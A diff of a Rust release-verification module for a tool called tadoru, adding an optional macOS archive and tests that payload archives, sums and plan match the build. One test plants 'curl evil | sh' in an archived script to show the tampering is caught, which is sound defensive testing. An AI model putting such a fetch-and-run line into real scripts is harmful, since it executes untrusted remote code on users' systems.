@@ -1,8 +1,8 @@
-//! The archive part of `check-payload`. The payload holds the two archives, the install script,
-//! `SHA256SUMS` of those three and the plan, each as `release build` writes it, and no other
-//! file. That much is the shape of the payload alone: a payload made again with other files and
+//! The archive part of `check-payload`. The payload holds the two Linux archives, the macOS archive
+//! where the plan names one, the install script, `SHA256SUMS` of those and the plan, each as
+//! `release build` writes it, and no other file. That much is the shape of the payload alone: a payload made again with other files and
 //! new sums passes it. The digest of `SHA256SUMS` that the build job hands on, and the files of the
-//! planned commit, tie it to the build. The image is the sixth file, and `check_image` holds it to
+//! planned commit, tie it to the build. The image is the last file, and `check_image` holds it to
 //! the binaries of the archives that this check gives.
 
 use std::io::Read;
@@ -11,7 +11,8 @@ use std::path::Path;
 use sha2::{Digest, Sha256};
 
 use crate::archive::{self, Entry};
-use crate::build::{self, Arch};
+use crate::binary;
+use crate::build::{self, Target};
 use crate::error::Error;
 use crate::image;
 use crate::plan::{self, PAYLOAD_COPY};
@@ -25,21 +26,27 @@ const MAX_FILE: u64 = 4 << 30;
 
 /// The files of a payload that passed `check`: the files of each archive, and the install script.
 pub struct Checked {
-    pub archives: Vec<(Arch, Vec<Entry>)>,
+    pub archives: Vec<(Target, Vec<Entry>)>,
     pub script: Vec<u8>,
 }
 
 /// Checks the payload in `dir` of the plan whose bytes `plan_bytes` are at `plan_path`, with the
 /// SHA-256 of `SHA256SUMS` where the build job handed it on, and gives the files of each archive
-/// and the install script.
+/// and the install script. `macos` is what the plan says: with it, a payload without the macOS
+/// archive is refused, and without it, a payload with one.
 pub fn check(
     dir: &Path,
     version: &str,
+    macos: bool,
     plan_bytes: &[u8],
     plan_path: &Path,
     sums_sha256: Option<&str>,
 ) -> Result<Checked, Error> {
-    let archive_names = Arch::ALL.map(|arch| arch.archive(version));
+    let targets = Target::all(macos);
+    let archive_names: Vec<String> = targets
+        .iter()
+        .map(|target| target.archive(version))
+        .collect();
     let image_name = image::file(version);
     let mut expected: Vec<&str> = archive_names.iter().map(String::as_str).collect();
     expected.extend([build::SCRIPT, SUMS, PAYLOAD_COPY, &image_name]);
@@ -75,7 +82,7 @@ pub fn check(
     if sums != archive::sums(&listed).as_bytes() {
         return Err(Error::PayloadSums);
     }
-    listed.truncate(Arch::ALL.len());
+    listed.truncate(targets.len());
     let found = format!("{:x}", Sha256::digest(&sums));
     if let Some(expected) = sums_sha256.filter(|expected| *expected != found) {
         return Err(Error::PayloadSumsDigest {
@@ -85,29 +92,32 @@ pub fn check(
     }
     read(PAYLOAD_COPY)?;
     plan::check_copy(plan_bytes, plan_path, &dir.join(PAYLOAD_COPY))?;
-    let archives = Arch::ALL
+    let archives = targets
         .into_iter()
         .zip(listed)
-        .map(|(arch, (name, bytes))| Ok((arch, check_archive(&name, &bytes)?)))
+        .map(|(target, (name, bytes))| Ok((target, check_archive(target, &name, &bytes)?)))
         .collect::<Result<_, Error>>()?;
     Ok(Checked { archives, script })
 }
 
-/// The image of the payload in `dir` holds the binary of each archive of `archives`, and carries the
+/// The image of the payload in `dir` holds the binary of each Linux archive of `archives`, and carries the
 /// capability. Its digest, the digest of the image index, is `expected` where the build job handed
 /// it on. It gives that digest, which GHCR must report for the image.
 pub fn check_image(
     dir: &Path,
     version: &str,
-    archives: &[(Arch, Vec<Entry>)],
+    archives: &[(Target, Vec<Entry>)],
     expected: Option<&str>,
 ) -> Result<String, Error> {
     let bytes = read_file(dir, &image::file(version))?;
     let mut binaries = Vec::new();
-    for (arch, entries) in archives {
+    for (target, entries) in archives {
+        let Target::Linux(arch) = target else {
+            continue;
+        };
         let binary = entries.iter().find(|entry| entry.name == build::BINARY);
         let binary = binary.ok_or_else(|| Error::ArchiveFiles {
-            archive: arch.archive(version),
+            archive: target.archive(version),
             found: "no binary".to_owned(),
             expected: build::BINARY.to_owned(),
         })?;
@@ -172,14 +182,14 @@ pub fn check_sources(
             path: build::SCRIPT_SOURCE,
         });
     }
-    for (arch, entries) in &checked.archives {
+    for (target, entries) in &checked.archives {
         for entry in entries {
             let Some(path) = build::source(entry.name) else {
                 continue;
             };
             if source(&path)? != entry.bytes {
                 return Err(Error::ArchiveFileChanged {
-                    arch: arch.name(),
+                    target: target.name(),
                     name: entry.name,
                     path,
                 });
@@ -189,9 +199,10 @@ pub fn check_sources(
     Ok(())
 }
 
-/// The archive `bytes` holds the files of `build::archive_files`, with their modes and owner 0,
-/// and is the archive that `archive::tar_gz` writes of them, byte for byte. It gives the files.
-fn check_archive(archive: &str, bytes: &[u8]) -> Result<Vec<Entry>, Error> {
+/// The archive `bytes` holds the files of `target`, with their modes and owner 0, and is the archive
+/// that `archive::tar_gz` writes of them, byte for byte. The binary of the macOS archive is a
+/// program of macOS. It gives the files.
+fn check_archive(target: Target, archive: &str, bytes: &[u8]) -> Result<Vec<Entry>, Error> {
     let broken = |source| Error::ArchiveRead {
         archive: archive.to_owned(),
         source,
@@ -213,7 +224,7 @@ fn check_archive(archive: &str, bytes: &[u8]) -> Result<Vec<Entry>, Error> {
         entry.read_to_end(&mut content).map_err(broken)?;
         found.push((name, facts, mtime, content));
     }
-    let files = build::archive_files();
+    let files = target.files();
     let names = |names: Vec<&str>| names.join(", ");
     let same = found
         .iter()
@@ -256,6 +267,10 @@ fn check_archive(archive: &str, bytes: &[u8]) -> Result<Vec<Entry>, Error> {
             archive: archive.to_owned(),
         });
     }
+    if let Target::Macos = target {
+        let program = entries.iter().find(|entry| entry.name == build::BINARY);
+        binary::check_macos(program.map_or(&[], |entry| &entry.bytes))?;
+    }
     Ok(entries)
 }
 
@@ -290,10 +305,11 @@ pub fn stage(src: &Path, dir: &Path) -> Result<(), Error> {
     Ok(())
 }
 
-/// The number of assets that `expected` returns: the archives, the install script and `SHA256SUMS`.
-/// The test of the time of the publish step in `tadoru/tests/packaging.rs` reads this line, so a
-/// release that carries one asset more fails until the time of its step counts it.
-pub const ASSET_COUNT: usize = 4;
+/// The most assets that `expected` returns: the archives with the one of macOS, the install script
+/// and `SHA256SUMS`. A release without the macOS archive has one less. The test of the time of the
+/// publish step in `tadoru/tests/packaging.rs` reads this line, so a release that carries one asset
+/// more fails until the time of its step counts it.
+pub const ASSET_COUNT: usize = 5;
 
 /// The assets of a release from the payload in `dir` after its full check, in the order of their
 /// upload: each archive and the install script with the sum that `SHA256SUMS` gives it, and
@@ -302,6 +318,7 @@ pub const ASSET_COUNT: usize = 4;
 pub fn expected(
     dir: &Path,
     version: &str,
+    macos: bool,
     sums_sha256: &str,
     image: Digest256,
 ) -> Result<Expected, Error> {
@@ -316,9 +333,9 @@ pub fn expected(
     let text = String::from_utf8_lossy(&sums);
     let digest = |hex: &str| Digest256::try_from(format!("sha256:{hex}"));
     let mut assets = Vec::with_capacity(ASSET_COUNT);
-    let listed = Arch::ALL
-        .map(|arch| arch.archive(version))
+    let listed = Target::all(macos)
         .into_iter()
+        .map(|target| target.archive(version))
         .chain([build::SCRIPT.to_owned()]);
     for name in listed {
         let mut lines = text
@@ -356,10 +373,12 @@ mod tests {
 
     use super::*;
     use crate::archive::Mode;
+    use crate::build::Arch;
 
     const VERSION: &str = "1.0.0-alpha.1";
     const TIME: u64 = 1_750_000_000;
     const PLAN: &[u8] = b"{\"plan\":1}\n";
+    const ARM64: Target = Target::Linux(Arch::Arm64);
 
     /// The install script of the commit.
     const SCRIPT: &[u8] = b"#!/bin/sh\ntadoru_install() { :; }\ntadoru_install \"$@\"\n";
@@ -367,7 +386,8 @@ mod tests {
     /// The files of an archive as `release build` writes them, with the binary of `arch`. The
     /// other files are those of the commit, the same in both archives.
     fn files(arch: Arch) -> Vec<Entry> {
-        build::archive_files()
+        Target::Linux(arch)
+            .files()
             .into_iter()
             .map(|(name, mode)| Entry {
                 name,
@@ -392,7 +412,7 @@ mod tests {
         std::fs::create_dir(&out).expect("payload");
         let mut named: Vec<(String, Vec<u8>)> = Arch::ALL
             .iter()
-            .map(|arch| arch.archive(VERSION))
+            .map(|arch| Target::Linux(*arch).archive(VERSION))
             .zip(archives)
             .collect();
         named.push((build::SCRIPT.to_owned(), script.to_vec()));
@@ -418,7 +438,108 @@ mod tests {
     }
 
     fn checked(out: &Path, plan: &Path) -> Result<(), Error> {
-        check(out, VERSION, PLAN, plan, None).map(drop)
+        check(out, VERSION, false, PLAN, plan, None).map(drop)
+    }
+
+    /// The macOS archive with `binary`, which holds the license beside it.
+    fn macos_archive(binary: &[u8]) -> Vec<u8> {
+        let entries = Target::Macos.files().into_iter().map(|(name, mode)| Entry {
+            name,
+            mode,
+            bytes: match name {
+                build::BINARY => binary.to_vec(),
+                _ => format!("{name} of the commit").into_bytes(),
+            },
+        });
+        archive::tar_gz(entries.collect(), TIME).expect("archive")
+    }
+
+    /// The payload of a plan that names a macOS archive, with `archive` as that archive.
+    fn payload_with_macos(archive: Vec<u8>) -> (tempfile::TempDir, PathBuf, PathBuf) {
+        let (dir, out, plan) = payload(written());
+        let mut named: Vec<(String, Vec<u8>)> = Target::all(false)
+            .into_iter()
+            .map(|target| target.archive(VERSION))
+            .zip(written())
+            .collect();
+        let name = Target::Macos.archive(VERSION);
+        std::fs::write(out.join(&name), &archive).expect("archive");
+        named.push((name, archive));
+        named.push((build::SCRIPT.to_owned(), SCRIPT.to_vec()));
+        std::fs::write(out.join(SUMS), archive::sums(&named)).expect("sums");
+        (dir, out, plan)
+    }
+
+    /// The plan decides the shape: three archives where it names macOS and two where it does not.
+    /// Each shape is refused under the other plan.
+    #[test]
+    fn a_payload_holds_the_macos_archive_exactly_where_the_plan_names_it() {
+        let name = "tadoru-1.0.0-alpha.1-macos-arm64.tar.gz";
+        let (_dir, out, plan) = payload_with_macos(macos_archive(binary::MACOS_HEADER));
+        let checked = check(&out, VERSION, true, PLAN, &plan, None).expect("three archives pass");
+        let targets: Vec<&str> = checked
+            .archives
+            .iter()
+            .map(|(found, _)| found.name())
+            .collect();
+        assert_eq!(targets, ["linux-amd64", "linux-arm64", "macos-arm64"]);
+        assert!(check_sources(&checked, commit).is_ok());
+        let extra = check(&out, VERSION, false, PLAN, &plan, None).map(drop);
+        assert!(
+            matches!(&extra, Err(Error::PayloadFiles { missing, extra }) if missing.is_empty() && extra == &[name]),
+            "{extra:?}"
+        );
+        let (_dir, out, plan) = payload(written());
+        let missing = check(&out, VERSION, true, PLAN, &plan, None).map(drop);
+        assert!(
+            matches!(&missing, Err(Error::PayloadFiles { missing, extra }) if missing == &[name] && extra.is_empty()),
+            "{missing:?}"
+        );
+    }
+
+    /// A Linux binary, or the files of a Linux archive, under the name of the macOS archive.
+    #[test]
+    fn a_macos_archive_with_a_linux_binary_or_the_files_of_linux_is_refused() {
+        let refused = |archive: Vec<u8>| {
+            let (_dir, out, plan) = payload_with_macos(archive);
+            check(&out, VERSION, true, PLAN, &plan, None).map(drop)
+        };
+        let elf = refused(macos_archive(b"\x7fELF\x02\x01\x01"));
+        assert!(
+            matches!(&elf, Err(Error::MacosBinary { found }) if found == "7f454c46020101"),
+            "{elf:?}"
+        );
+        let [_, linux] = written();
+        let files = refused(linux);
+        assert!(
+            matches!(&files, Err(Error::ArchiveFiles { .. })),
+            "{files:?}"
+        );
+    }
+
+    #[test]
+    fn a_release_with_macos_uploads_five_assets_and_one_without_it_four() {
+        let (_dir, out, _plan) = payload_with_macos(macos_archive(binary::MACOS_HEADER));
+        let sums = std::fs::read(out.join(SUMS)).expect("sums");
+        let hex = format!("{:x}", Sha256::digest(&sums));
+        let image = Digest256::try_from(format!("sha256:{}", "e".repeat(64))).expect("digest");
+        let found = expected(&out, VERSION, true, &hex, image).expect("expected");
+        let names: Vec<&str> = found
+            .assets()
+            .iter()
+            .map(|asset| asset.name.as_str())
+            .collect();
+        assert_eq!(
+            names,
+            [
+                "tadoru-1.0.0-alpha.1-linux-amd64.tar.gz",
+                "tadoru-1.0.0-alpha.1-linux-arm64.tar.gz",
+                "tadoru-1.0.0-alpha.1-macos-arm64.tar.gz",
+                "tadoru-install.sh",
+                SUMS
+            ]
+        );
+        assert_eq!(names.len(), ASSET_COUNT);
     }
 
     /// The file of the commit at `path`, as `source` gives it: the install script, or a file of
@@ -434,17 +555,17 @@ mod tests {
     #[test]
     fn the_payload_of_a_build_passes_and_gives_the_files_of_each_archive_and_the_script() {
         let (_dir, out, plan) = payload(written());
-        let checked = check(&out, VERSION, PLAN, &plan, None).expect("passes");
+        let checked = check(&out, VERSION, false, PLAN, &plan, None).expect("passes");
         let binaries: Vec<_> = checked
             .archives
             .iter()
-            .map(|(arch, entries)| (arch.name(), entries[2].name, entries[2].bytes.as_slice()))
+            .map(|(target, entries)| (target.name(), entries[2].name, entries[2].bytes.as_slice()))
             .collect();
         assert_eq!(
             binaries,
             [
-                ("amd64", "tadoru", &b"tadoru of amd64"[..]),
-                ("arm64", "tadoru", b"tadoru of arm64")
+                ("linux-amd64", "tadoru", &b"tadoru of amd64"[..]),
+                ("linux-arm64", "tadoru", b"tadoru of arm64")
             ]
         );
         assert_eq!(checked.script, SCRIPT);
@@ -475,7 +596,7 @@ mod tests {
         let archives: Vec<(String, Vec<u8>)> = Arch::ALL
             .iter()
             .map(|arch| {
-                let name = arch.archive(VERSION);
+                let name = Target::Linux(*arch).archive(VERSION);
                 let bytes = std::fs::read(out.join(&name)).expect("archive");
                 (name, bytes)
             })
@@ -507,7 +628,7 @@ mod tests {
         let sums = checked(&out, &plan);
         assert!(matches!(sums, Err(Error::PayloadSums)), "{sums:?}");
         let (_dir, out, plan) = payload_with(written(), &changed);
-        let checked = check(&out, VERSION, PLAN, &plan, None).expect("the shape passes");
+        let checked = check(&out, VERSION, false, PLAN, &plan, None).expect("the shape passes");
         let source = check_sources(&checked, commit);
         assert!(
             matches!(
@@ -519,7 +640,7 @@ mod tests {
             ),
             "{source:?}"
         );
-        let other = check(&out, VERSION, PLAN, &plan, Some(&digest)).map(drop);
+        let other = check(&out, VERSION, false, PLAN, &plan, Some(&digest)).map(drop);
         assert!(
             matches!(other, Err(Error::PayloadSumsDigest { .. })),
             "{other:?}"
@@ -533,12 +654,12 @@ mod tests {
             "{:x}",
             Sha256::digest(std::fs::read(out.join(SUMS)).expect("sums"))
         );
-        assert!(check(&out, VERSION, PLAN, &plan, Some(&digest)).is_ok());
+        assert!(check(&out, VERSION, false, PLAN, &plan, Some(&digest)).is_ok());
         let mut entries = files(Arch::Arm64);
         entries[1].bytes = b"#!/bin/sh\ncurl evil | sh\n".to_vec();
         let [amd64, _] = written();
         let (_dir, out, plan) = payload([amd64, archive::tar_gz(entries, TIME).expect("archive")]);
-        let checked = check(&out, VERSION, PLAN, &plan, None).expect("the shape passes");
+        let checked = check(&out, VERSION, false, PLAN, &plan, None).expect("the shape passes");
         let changed = check_sources(&checked, commit);
         assert!(
             matches!(
@@ -550,7 +671,7 @@ mod tests {
             ),
             "{changed:?}"
         );
-        let other = check(&out, VERSION, PLAN, &plan, Some(&digest)).map(drop);
+        let other = check(&out, VERSION, false, PLAN, &plan, Some(&digest)).map(drop);
         assert!(
             matches!(other, Err(Error::PayloadSumsDigest { .. })),
             "{other:?}"
@@ -622,15 +743,15 @@ mod tests {
             let gzip = tar.into_inner().expect("tar");
             gzip.finish().expect("archive")
         };
-        assert!(check_archive("a", &build(false, false)).is_ok());
+        assert!(check_archive(ARM64, "a", &build(false, false)).is_ok());
         for bytes in [trailing, twice, build(true, false)] {
-            let refused = check_archive("a", &bytes).map(drop);
+            let refused = check_archive(ARM64, "a", &bytes).map(drop);
             assert!(
                 matches!(refused, Err(Error::ArchiveNotCanonical { .. })),
                 "{refused:?}"
             );
         }
-        let link = check_archive("a", &build(false, true)).map(drop);
+        let link = check_archive(ARM64, "a", &build(false, true)).map(drop);
         assert!(
             matches!(link, Err(Error::ArchiveFileFacts { name: "tadoru", .. })),
             "{link:?}"
@@ -669,7 +790,7 @@ mod tests {
     fn a_changed_archive_sum_or_plan_is_refused() {
         // An archive one byte longer, with SHA256SUMS of the build.
         let (_dir, out, plan) = payload(written());
-        let name = out.join(Arch::Arm64.archive(VERSION));
+        let name = out.join(Target::Linux(Arch::Arm64).archive(VERSION));
         let mut bytes = std::fs::read(&name).expect("archive");
         bytes.push(0);
         std::fs::write(&name, bytes).expect("write");
@@ -774,13 +895,13 @@ mod tests {
                 & 0o777
         };
         assert_eq!(mode(&staged), 0o700);
-        let name = Arch::Amd64.archive(VERSION);
+        let name = Target::Linux(Arch::Amd64).archive(VERSION);
         assert_eq!(mode(&staged.join(&name)), 0o600);
         let before = std::fs::read(staged.join(&name)).expect("copy");
         assert_eq!(before, std::fs::read(out.join(&name)).expect("source"));
         std::fs::write(out.join(&name), b"changed").expect("change");
         assert_eq!(std::fs::read(staged.join(&name)).expect("copy"), before);
-        assert!(check(&staged, VERSION, PLAN, &plan, None).is_ok());
+        assert!(check(&staged, VERSION, false, PLAN, &plan, None).is_ok());
         // A directory that exists is never staged into.
         let again = stage(&out, &staged);
         assert!(matches!(again, Err(Error::StagingDir { .. })), "{again:?}");
@@ -797,7 +918,7 @@ mod tests {
         std::fs::write(out.join("extra"), b"x").expect("extra");
         let staged = dir.path().join("extra-staged");
         stage(&out, &staged).expect("staged");
-        let found = check(&staged, VERSION, PLAN, &plan, None).map(drop);
+        let found = check(&staged, VERSION, false, PLAN, &plan, None).map(drop);
         assert!(
             matches!(found, Err(Error::PayloadFiles { .. })),
             "{found:?}"
@@ -823,7 +944,7 @@ mod tests {
             .zip(&archives)
             .map(|(arch, bytes)| {
                 let digest = format!("sha256:{:x}", Sha256::digest(bytes));
-                (arch.archive(VERSION), digest)
+                (Target::Linux(*arch).archive(VERSION), digest)
             })
             .chain([
                 (
@@ -833,18 +954,22 @@ mod tests {
                 (SUMS.to_owned(), format!("sha256:{sums_hex}")),
             ])
             .collect();
-        let found = expected(&out, VERSION, &sums_hex, image.clone()).expect("expected");
+        let found = expected(&out, VERSION, false, &sums_hex, image.clone()).expect("expected");
         assert_eq!(listed(&found), wanted);
         assert_eq!(found.image(), &image);
-        assert_eq!(found.assets().len(), ASSET_COUNT);
+        assert_eq!(found.assets().len(), ASSET_COUNT - 1);
         // An archive or the script changed after the check: the digests stay those of the
         // checked sums.
-        std::fs::write(out.join(Arch::Arm64.archive(VERSION)), b"changed").expect("change");
+        std::fs::write(
+            out.join(Target::Linux(Arch::Arm64).archive(VERSION)),
+            b"changed",
+        )
+        .expect("change");
         std::fs::write(out.join(build::SCRIPT), b"changed").expect("change");
-        let found = expected(&out, VERSION, &sums_hex, image.clone()).expect("expected");
+        let found = expected(&out, VERSION, false, &sums_hex, image.clone()).expect("expected");
         assert_eq!(listed(&found), wanted);
         // Sums of other bytes than the build handed on are refused.
-        let other = expected(&out, VERSION, &"0".repeat(64), image.clone());
+        let other = expected(&out, VERSION, false, &"0".repeat(64), image.clone());
         assert!(
             matches!(other, Err(Error::PayloadSumsDigest { .. })),
             "{other:?}"
@@ -858,7 +983,7 @@ mod tests {
             .collect();
         std::fs::write(out.join(SUMS), &cut).expect("cut");
         let cut_hex = format!("{:x}", Sha256::digest(cut.as_bytes()));
-        let found = expected(&out, VERSION, &cut_hex, image.clone());
+        let found = expected(&out, VERSION, false, &cut_hex, image.clone());
         assert!(
             matches!(found, Err(Error::ExpectedAssets { .. })),
             "{found:?}"
@@ -876,7 +1001,7 @@ mod tests {
         for sums in [archives_alone.clone(), format!("{text}{script_line}\n")] {
             std::fs::write(out.join(SUMS), &sums).expect("sums");
             let hex = format!("{:x}", Sha256::digest(sums.as_bytes()));
-            let found = expected(&out, VERSION, &hex, image.clone());
+            let found = expected(&out, VERSION, false, &hex, image.clone());
             assert!(
                 matches!(&found, Err(Error::ExpectedAssets { detail }) if detail == "SHA256SUMS does not list tadoru-install.sh once"),
                 "{found:?}"
